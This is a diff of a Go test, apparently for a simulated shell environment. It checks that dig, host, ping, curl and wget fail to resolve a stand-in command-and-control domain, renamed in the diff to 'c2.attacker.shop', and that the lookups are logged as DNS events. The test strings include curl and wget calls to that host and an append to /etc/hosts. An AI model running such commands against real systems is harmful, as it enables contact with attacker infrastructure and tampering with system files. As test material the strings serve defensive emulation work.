@@ -595,21 +595,21 @@ func TestLoopsEndWhenNobodyReads(t *testing.T) {
 func TestLookups(t *testing.T) {
 	b := newSeat(t)
 	m := b.d.Machine
-	b.wants("dig +short pool.attacker.shop; echo $?", "0\n")
-	b.has("dig pool.attacker.shop", "status: SERVFAIL")
-	b.has("host nosuch.invalid; host pool.attacker.shop", "not found: 3(NXDOMAIN)", "not found: 2(SERVFAIL)")
-	b.has("ping -c1 pool.attacker.shop 2>&1; echo $?", "ping: pool.attacker.shop: Temporary failure in name resolution", "2")
+	b.wants("dig +short c2.attacker.shop; echo $?", "0\n")
+	b.has("dig c2.attacker.shop", "status: SERVFAIL")
+	b.has("host nosuch.invalid; host c2.attacker.shop", "not found: 3(NXDOMAIN)", "not found: 2(SERVFAIL)")
+	b.has("ping -c1 c2.attacker.shop 2>&1; echo $?", "ping: c2.attacker.shop: Temporary failure in name resolution", "2")
 	b.has("ping -c1 nosuch.invalid 2>&1", "ping: nosuch.invalid: Name or service not known")
-	b.has("curl http://pool.attacker.shop/x 2>&1", "curl: (6) Could not resolve host: pool.attacker.shop")
-	b.has("wget http://pool.attacker.shop/x 2>&1", "Resolving pool.attacker.shop (pool.attacker.shop)... failed: Temporary failure in name resolution.", "wget: unable to resolve host address ‘pool.attacker.shop’")
+	b.has("curl http://c2.attacker.shop/x 2>&1", "curl: (6) Could not resolve host: c2.attacker.shop")
+	b.has("wget http://c2.attacker.shop/x 2>&1", "Resolving c2.attacker.shop (c2.attacker.shop)... failed: Temporary failure in name resolution.", "wget: unable to resolve host address ‘c2.attacker.shop’")
 	b.has("dig +short one.one.one.one", "1.1.1.1\n")
 	b.wants("dig +short -x 8.8.8.8", "dns.google.\n")
-	b.wants("echo 192.0.2.9 pool.attacker.shop >> /etc/hosts; getent hosts pool.attacker.shop | awk '{print $1}'", "192.0.2.9\n")
+	b.wants("echo 192.0.2.9 c2.attacker.shop >> /etc/hosts; getent hosts c2.attacker.shop | awk '{print $1}'", "192.0.2.9\n")
 	// Everything that is asked for the machine's own address says the same.
 	b.wants("dig +short myip.opendns.com @resolver1.opendns.com", m.PublicIP.String()+"\n")
 	b.wants("curl -s ifconfig.me", m.PublicIP.String())
 	for _, e := range b.events(event.DNSQuery) {
-		if e.Host == "pool.attacker.shop" {
+		if e.Host == "c2.attacker.shop" {
 			return
 		}
 	}
